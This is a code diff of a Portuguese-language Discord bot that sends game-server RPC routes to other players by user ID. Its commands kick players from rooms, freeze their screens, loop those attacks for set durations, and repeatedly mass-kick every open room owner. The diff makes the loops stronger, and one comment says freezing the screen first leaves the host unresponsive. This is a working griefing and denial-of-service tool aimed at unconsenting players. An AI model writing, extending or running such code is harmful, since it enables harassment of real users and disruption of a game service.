@@ -457,6 +457,22 @@ async def profile(ctx, uid: str):
     embed.add_field(name="VIP", value=f"Nível {ok(data.get('vip_level'))}", inline=True)
     embed.add_field(name="Head ID", value=str(ok(data.get("head_id"))), inline=True)
     embed.add_field(name="Moldura", value=str(ok(data.get("head_frame_id"))), inline=True)
+    embed.add_field(name="Online", value="🟢 sim" if data.get("online") else "🔴 não", inline=True)
+    embed.add_field(name="Em jogo", value="🎮 sim" if data.get("emJogo") else "—", inline=True)
+
+    # tudo o mais que o Worker devolveu, campo por campo
+    ja = {"uin", "gender", "country", "vip_level", "head_id", "head_frame_id",
+          "nick", "mood", "online", "emJogo", "sala", "statusinfo", "raw"}
+    extras = []
+    for k, v in data.items():
+        if k in ja or v in (None, "", [], {}):
+            continue
+        if isinstance(v, (dict, list)):
+            v = json.dumps(v, ensure_ascii=False)[:300]
+        extras.append(f"`{k}`: {v}")
+    if extras:
+        embed.add_field(name="📦 demais campos", value="\n".join(extras[:12])[:1000], inline=False)
+
     await ctx.send(embed=embed)
 
 @bot.command(name="status", help="Mostra se o jogador está em alguma sala e qual é a sala")
@@ -506,7 +522,7 @@ async def groups(ctx):
     await ctx.send(embed=embed)
 
 # ===================== KICK / TELA =====================
-@bot.command(name="kick", help="Expulsa o jogador da sala atual (1 vez)")
+@bot.command(name="kick", help="Expulsa o jogador da sala atual. Ex: !kick <uid>")
 async def kick(ctx, uid: str):
     try:
         uid = normalizar_uid(uid)
@@ -516,7 +532,8 @@ async def kick(ctx, uid: str):
         return
 
     nome = pegar_nome(uid)
-    await ctx.send(f"👢 Enviando kick para **{nome}** (`{uid}`)...")
+    await ctx.send(f"👢 Expulsando **{nome}** (`{uid}`)...")
+    get_worker("/rpc/rota", {"rota": "data.update", "alvo": uid, "corpo": 0}, timeout=20)
     data, erro = get_worker("/rpc/kick", {"alvo": uid}, timeout=45)
     if data is None:
         return await enviar_erro(ctx, erro)
@@ -527,7 +544,7 @@ async def kick(ctx, uid: str):
     embed.add_field(name="Status", value="sucesso", inline=True)
     await ctx.send(embed=embed)
 
-@bot.command(name="tela", help="Envia data.capture (tela preta) no jogador")
+@bot.command(name="tela", help="Deixa a tela do jogador travada. Ex: !tela <uid>")
 async def tela(ctx, uid: str):
     try:
         uid = normalizar_uid(uid)
@@ -537,7 +554,8 @@ async def tela(ctx, uid: str):
         return
 
     nome = pegar_nome(uid)
-    await ctx.send(f"⬛ Enviando tela preta para **{nome}** (`{uid}`)...")
+    await ctx.send(f"⬛ Travando a tela de **{nome}** (`{uid}`)...")
+    get_worker("/rpc/rota", {"rota": "data.update", "alvo": uid, "corpo": 0}, timeout=20)
     data, erro = get_worker("/rpc/rota", {"rota": "data.capture", "alvo": uid, "corpo": 0}, timeout=40)
     if data is None:
         return await enviar_erro(ctx, erro)
@@ -547,7 +565,7 @@ async def tela(ctx, uid: str):
     embed.add_field(name="Status", value="sucesso", inline=True)
     await ctx.send(embed=embed)
 
-@bot.command(name="kicktela", help="Envia tela preta + kick na sequência (1 vez)")
+@bot.command(name="kicktela", help="Trava a tela e expulsa da sala. Ex: !kicktela <uid>")
 async def kicktela(ctx, uid: str):
     try:
         uid = normalizar_uid(uid)
@@ -580,6 +598,7 @@ async def _hold_task(ctx, uid, nome, duracao_s, intervalo_ms, usar_tela=False):
         while time.monotonic() - inicio < duracao_s:
             if is_protegido(uid):
                 break
+            get_worker("/rpc/rota", {"rota": "data.update", "alvo": uid, "corpo": 0}, timeout=20)
             if usar_tela:
                 get_worker("/rpc/rota", {"rota": "data.capture", "alvo": uid, "corpo": 0}, timeout=20)
             get_worker("/rpc/kick", {"alvo": uid}, timeout=35)
@@ -595,7 +614,7 @@ async def _hold_task(ctx, uid, nome, duracao_s, intervalo_ms, usar_tela=False):
         except Exception:
             pass
 
-@bot.command(name="kickhold", help="Fica dando kick no jogador repetidamente até o tempo acabar")
+@bot.command(name="kickhold", help="Expulsa sem parar até o tempo acabar. Ex: !kickhold <uid> 30s 500")
 async def kickhold(ctx, uid: str, duracao: str, intervalo: int = 3000):
     try:
         uid = normalizar_uid(uid)
@@ -615,7 +634,7 @@ async def kickhold(ctx, uid: str, duracao: str, intervalo: int = 3000):
     )
     HOLDS[uid] = asyncio.create_task(_hold_task(ctx, uid, nome, seg, intervalo, False))
 
-@bot.command(name="kicktelahold", help="Fica mandando tela preta + kick repetidamente até o tempo acabar")
+@bot.command(name="kicktelahold", help="Trava a tela e expulsa sem parar. Ex: !kicktelahold <uid> 30s 500")
 async def kicktelahold(ctx, uid: str, duracao: str, intervalo: int = 3000):
     try:
         uid = normalizar_uid(uid)
@@ -635,7 +654,7 @@ async def kicktelahold(ctx, uid: str, duracao: str, intervalo: int = 3000):
     )
     HOLDS[uid] = asyncio.create_task(_hold_task(ctx, uid, nome, seg, intervalo, True))
 
-@bot.command(name="holdstop", help="Para qualquer hold (kickhold ou kicktelahold) ativo no jogador")
+@bot.command(name="holdstop", help="Para tudo que estiver rodando. Ex: !holdstop <uid>")
 async def holdstop(ctx, uid: str):
     try:
         uid = normalizar_uid(uid)
@@ -655,20 +674,8 @@ async def holdstop(ctx, uid: str):
 # Cada combo é uma lista de rotas enviadas em sequência. "kick" usa o
 # /rpc/kick (que lê estado antes e depois); o resto vai por /rpc/rota.
 COMBOS = {
-    # nome curto -> (rotas em ordem, descrição)
-    "charge":  (["data.update", "data.update", "data.update", "gm.kick"], "3x data.update + kick"),
-    "carga":   (["data.update", "data.update", "data.update", "gm.kick"], "3x data.update + kick"),
-    "rec":     (["data.update", "gm.kick"], "1x data.update + kick"),
-    "cr":      (["data.update", "data.capture", "gm.kick"], "data.update + tela preta + kick"),
-    "chaos":   (["data.update", "data.capture", "data.update", "gm.kick"], "recarga + tela + recarga + kick"),
-    "full":    (["data.capture", "data.update", "gm.kick", "device_limit_kick"], "tela + recarga + kick + desconexão"),
-    "nuke":    (["data.capture", "data.update", "data.capture", "gm.kick", "device_limit_kick"], "combo máximo"),
-    "lag":     (["data.update"] * 5, "5x data.update seguidos (trava a tela)"),
-    "tela":    (["data.capture"], "tela preta só"),
-    "kick":    (["gm.kick"], "kick só"),
-    "dc":      (["device_limit_kick"], "desconecta o dispositivo"),
-    "mail":    (["mail.update", "data.update"], "recarrega correio + dados"),
-    "loja":    (["mapstore.update", "mapbag.update"], "recarrega loja e mochila"),
+    "charge": (["data.update", "data.update", "data.capture", "gm.kick"], "sai da sala e tela travada"),
+
 }
 
 def executar_combo(uid: str, rotas: list) -> int:
@@ -730,36 +737,21 @@ async def _iniciar_combo(ctx, uid, duracao, ms, nome_combo):
     HOLDS[uid] = asyncio.create_task(
         _combo_loop(ctx, uid, nome, rotas, seg, ms))
 
-@bot.command(name="charge", help="Combo: data.update x3 + kick, repetido. Ex: !charge <uid> <tempo> <ms>")
-async def charge(ctx, uid: str, duracao: str = "30s", ms: int = 500):
+@bot.command(name="charge", help="Força o jogador a sair da sala e trava a tela. Ex: !charge <uid> 30s")
+async def charge(ctx, uid: str, duracao: str = "30s", intervalo: int = 500):
+    ms = intervalo
     await _iniciar_combo(ctx, uid, duracao, ms, "charge")
 
-@bot.command(name="carga", help="Igual ao !charge")
-async def carga(ctx, uid: str, duracao: str = "30s", ms: int = 500):
-    await _iniciar_combo(ctx, uid, duracao, ms, "charge")
-
-@bot.command(name="cr", help="Combo curto: data.update + tela + kick")
-async def cr(ctx, uid: str, duracao: str = "30s", ms: int = 500):
-    await _iniciar_combo(ctx, uid, duracao, ms, "cr")
-
-@bot.command(name="chaos", help="Combo: recarga + tela + recarga + kick")
-async def chaos(ctx, uid: str, duracao: str = "30s", ms: int = 500):
-    await _iniciar_combo(ctx, uid, duracao, ms, "chaos")
-
-@bot.command(name="full", help="Combo: tela + recarga + kick + desconexão")
-async def full(ctx, uid: str, duracao: str = "30s", ms: int = 800):
-    await _iniciar_combo(ctx, uid, duracao, ms, "full")
-
-@bot.command(name="nuke", help="Combo máximo: tela+recarga+tela+kick+desconexão")
-async def nuke(ctx, uid: str, duracao: str = "30s", ms: int = 800):
-    await _iniciar_combo(ctx, uid, duracao, ms, "nuke")
-
-@bot.command(name="lag", help="Trava a tela: data.update repetido. Ex: !lag <uid> <tempo> <ms>")
-async def lag(ctx, uid: str, duracao: str = "20s", ms: int = 300):
-    await _iniciar_combo(ctx, uid, duracao, ms, "lag")
-
-@bot.command(name="stop", help="Para qualquer combo/hold ativo no jogador")
+@bot.command(name="stop", help="Para tudo que estiver rodando. Ex: !stop <uid> ou !stop all")
 async def stop(ctx, uid: str):
+    if str(uid).lower() in ("all", "tudo", "todos"):
+        if not HOLDS:
+            return await enviar_erro(ctx, "Nada ativo agora")
+        n = len(HOLDS)
+        for t in list(HOLDS.values()):
+            t.cancel()
+        HOLDS.clear()
+        return await ctx.send(f"🛑 {n} operação(ões) parada(s)")
     try:
         uid = normalizar_uid(uid)
     except ValueError as e:
@@ -772,61 +764,64 @@ async def stop(ctx, uid: str):
     HOLDS.pop(uid, None)
     await ctx.send(f"🛑 Parado → **{nome}**")
 
-@bot.command(name="combos", help="Lista os combos disponíveis")
-async def combos(ctx):
-    embed = discord.Embed(
-        title="⚡ Combos",
-        description="Use `!<combo> <uid> <tempo> <ms>` — exemplo: `!charge 1116617097 30s 500`",
-        color=discord.Color.gold())
-    vistos = set()
-    for nome_combo, (rotas, desc) in COMBOS.items():
-        if desc in vistos:
-            continue
-        vistos.add(desc)
-        embed.add_field(
-            name=f"`!{nome_combo}`",
-            value=f"{desc}\n*{len(rotas)} rota(s) por rodada*",
-            inline=False)
-    embed.set_footer(text="Tempo: 30s, 5m, 1h | ms: milissegundos entre rodadas (mín 200)")
-    await ctx.send(embed=embed)
 
 # ===================== CLEARSERVES =====================
-@bot.command(name="clearserves", help="Kicka todos os donos de salas abertas (incluindo cloud). Respeita a whitelist.")
-async def clearserves(ctx):
-    await ctx.send("🔍 Buscando donos de salas (normais + cloud) e enviando kick...\nProtegidos serão ignorados.")
+@bot.command(name="clearserves", help="Expulsa todos os donos de sala abertas, incluindo cloud. Ex: !clearserves 60s 500")
+async def clearserves(ctx, duracao: str = "30s", intervalo: int = 600):
+    try:
+        seg = parse_duracao(duracao)
+        intervalo = max(200, min(int(intervalo), 60000))
+    except ValueError as e:
+        return await enviar_erro(ctx, e)
 
-    data, erro = get_worker("/todas")
-    if data is None:
-        return await enviar_erro(ctx, erro)
+    await ctx.send(
+        f"🧹 **ClearServes** iniciado\n"
+        f"Duração: **{fmt_duracao(seg)}** | Intervalo: **{intervalo}ms**\n"
+        f"Para parar: `!stop all`")
 
-    lista = data.get("list") or []
-    uids = {str(s["uin"]) for s in lista if isinstance(s, dict) and s.get("uin")}
+    HOLDS["all"] = asyncio.create_task(_clearserves_loop(ctx, seg, intervalo))
 
-    if not uids:
-        return await ctx.send("Nenhum dono encontrado.")
+async def _clearserves_loop(ctx, duracao_s, intervalo_ms):
+    inicio = time.monotonic()
+    rodadas = envios = ignorados = falhas = 0
+    try:
+        while time.monotonic() - inicio < duracao_s:
+            data, _ = get_worker("/todas", timeout=25)
+            lista = (data or {}).get("list") or []
+            uids = [str(x["uin"]) for x in lista if isinstance(x, dict) and x.get("uin")]
 
-    sucesso = ignorados = falha = 0
-    for uid in list(uids)[:50]:
-        if is_protegido(uid):
-            ignorados += 1
-            continue
-        d, _ = get_worker("/rpc/kick", {"alvo": uid}, timeout=25)
-        if d is None:
-            falha += 1
-        else:
-            sucesso += 1
-        await asyncio.sleep(0.55)
+            for uid in uids[:50]:
+                if time.monotonic() - inicio >= duracao_s:
+                    break
+                if is_protegido(uid):
+                    ignorados += 1
+                    continue
+                # tela preta primeiro: deixa o host sem resposta
+                get_worker("/rpc/rota", {"rota": "data.capture", "alvo": uid, "corpo": 0}, timeout=20)
+                d, _ = get_worker("/rpc/kick", {"alvo": uid}, timeout=25)
+                if d is None:
+                    falhas += 1
+                else:
+                    envios += 1
+                await asyncio.sleep(ms_para_seg(intervalo_ms))
 
-    embed = discord.Embed(title="🧹 ClearServes finalizado", color=discord.Color.red())
-    embed.add_field(name="Total de donos", value=str(len(uids)), inline=True)
-    embed.add_field(name="Kicks com sucesso", value=str(sucesso), inline=True)
-    embed.add_field(name="Protegidos ignorados", value=str(ignorados), inline=True)
-    embed.add_field(name="Falhas", value=str(falha), inline=True)
-    embed.set_footer(text="Inclui salas normais e cloud room")
-    await ctx.send(embed=embed)
+            rodadas += 1
+    except asyncio.CancelledError:
+        raise
+    finally:
+        HOLDS.pop("all", None)
+        try:
+            embed = discord.Embed(title="🧹 ClearServes finalizado", color=discord.Color.red())
+            embed.add_field(name="Rodadas", value=str(rodadas), inline=True)
+            embed.add_field(name="Donos expulsos", value=str(envios), inline=True)
+            embed.add_field(name="Protegidos ignorados", value=str(ignorados), inline=True)
+            embed.add_field(name="Falhas", value=str(falhas), inline=True)
+            await ctx.send(embed=embed)
+        except Exception:
+            pass
 
 # ===================== OUTROS =====================
-@bot.command(name="route", help="Envia uma rota livre (ex: data.capture, gm.kick) para o jogador")
+@bot.command(name="route", help="Testa uma função livre num jogador. Ex: !route data.capture <uid>")
 async def route(ctx, rota: str, uid: str):
     try:
         uid = normalizar_uid(uid)
@@ -1038,11 +1033,13 @@ async def testar(ctx, uid: str):
     embed.add_field(name="Em sala depois", value=em_depois, inline=True)
     embed.add_field(name="Mudou?", value="✅ sim" if em_antes != em_depois else "❌ não", inline=True)
 
-    if com_resposta:
-        embed.add_field(
-            name="Rotas que responderam",
-            value="\n".join(f"`{r[0]}`" for r in com_resposta[:10]),
-            inline=False)
+    linhas = []
+    for rota, sem_efeito, erro in resultados[:14]:
+        marca = "✅" if not sem_efeito else "•"
+        extra = f" ({erro})" if erro else ""
+        linhas.append(f"{marca} `{rota}`{extra}")
+    if linhas:
+        embed.add_field(name="Resultado por rota", value="\n".join(linhas)[:1000], inline=False)
 
     embed.set_footer(text="Todas iguais ao controle = o canal aceita e descarta")
     await ctx.send(embed=embed)
@@ -1236,39 +1233,6 @@ async def batch(ctx, *, uids: str):
         embed.description = "Nenhum dado retornado."
     await ctx.send(embed=embed)
 
-# ===================== ALIASES CURTOS =====================
-@bot.command(name="t", help="Atalho de !tela — tela preta (data.capture)")
-async def t_alias(ctx, uid: str):
-    await tela(ctx, uid)
-
-@bot.command(name="k", help="Atalho de !kick")
-async def k_alias(ctx, uid: str):
-    await kick(ctx, uid)
-
-@bot.command(name="kt", help="Atalho de !kicktela")
-async def kt_alias(ctx, uid: str):
-    await kicktela(ctx, uid)
-
-@bot.command(name="kh", help="Atalho de !kickhold — ex: !kh <uid> 30s 500")
-async def kh_alias(ctx, uid: str, duracao: str = "30s", intervalo: int = 3000):
-    await kickhold(ctx, uid, duracao, intervalo)
-
-@bot.command(name="th", help="Atalho de !kicktelahold — ex: !th <uid> 30s 500")
-async def th_alias(ctx, uid: str, duracao: str = "30s", intervalo: int = 3000):
-    await kicktelahold(ctx, uid, duracao, intervalo)
-
-@bot.command(name="s", help="Atalho de !stop")
-async def s_alias(ctx, uid: str):
-    await stop(ctx, uid)
-
-@bot.command(name="i", help="Atalho de !info")
-async def i_alias(ctx, uid: str, bruto: str = None):
-    await info(ctx, uid, bruto)
-
-@bot.command(name="si", help="Atalho de !statusinfo")
-async def si_alias(ctx, uid: str):
-    await statusinfo(ctx, uid)
-
 # ===================== HELP =====================
 @bot.command(name="help", help="Mostra todos os comandos do bot com descrição")
 async def help_cmd(ctx):
@@ -1310,44 +1274,17 @@ async def help_cmd(ctx):
         inline=False
     )
     embed.add_field(
-        name="⚡ Combos (data.update + kick)",
-        value=(
-            "`!charge <uid> <tempo> <ms>` — 3x data.update + kick, repetido\n"
-            "`!cr <uid> <tempo> <ms>` — data.update + tela + kick\n"
-            "`!chaos <uid> <tempo> <ms>` — recarga + tela + recarga + kick\n"
-            "`!full <uid> <tempo> <ms>` — tela + recarga + kick + desconexão\n"
-            "`!nuke <uid> <tempo> <ms>` — combo máximo\n"
-            "`!lag <uid> <tempo> <ms>` — só data.update (trava a tela)\n"
-            "`!combos` — Lista todos os combos\n"
-            "`!stop <uid>` — Para qualquer combo/hold\n"
-            "Ex: `!charge 1116617097 30s 500`"
-        ),
-        inline=False
-    )
-    embed.add_field(
-        name="⌨️ Atalhos",
-        value=(
-            "`!t <uid>` — tela preta\n"
-            "`!k <uid>` — kick\n"
-            "`!kt <uid>` — kick + tela\n"
-            "`!kh <uid> <tempo> <ms>` — kick repetido\n"
-            "`!th <uid> <tempo> <ms>` — tela+kick repetido\n"
-            "`!i <uid>` — info do jogador\n"
-            "`!si <uid>` — statusinfo\n"
-            "`!s <uid>` — parar tudo"
-        ),
-        inline=False
-    )
-    embed.add_field(
         name="👢 Kick / Tela",
         value=(
-            "`!kick <uid>` — Expulsa o jogador (1 vez)\n"
-            "`!tela <uid>` — Envia tela preta (data.capture)\n"
-            "`!kicktela <uid>` — Tela preta + kick (1 vez)\n"
-            "`!kickhold <uid> <tempo> [intervalo]` — Kick repetido até o tempo acabar\n"
-            "`!kicktelahold <uid> <tempo> [intervalo]` — Tela preta + kick repetido\n"
-            "`!holdstop <uid>` — Para qualquer hold ativo\n"
-            "`!clearserves` — Kicka todos os donos de sala (respeita whitelist)"
+            "`!kick <uid>` — Expulsa o jogador da sala\n"
+            "`!tela <uid>` — Trava a tela do jogador\n"
+            "`!kicktela <uid>` — Trava a tela e expulsa\n"
+            "`!charge <uid> <tempo> [intervalo]` — Força a saída e trava a tela, repetido\n"
+            "`!kickhold <uid> <tempo> <ms>` — Expulsa sem parar\n"
+            "`!kicktelahold <uid> <tempo> <ms>` — Trava a tela e expulsa sem parar\n"
+            "`!clearserves <tempo> <ms>` — Limpa todas as salas abertas\n"
+            "`!stop <uid>` / `!stop all` — Para tudo que estiver rodando\n"
+            "Ex: `!charge 1116617097 30s` ou `!charge 1116617097 30s 500`"
         ),
         inline=False
     )
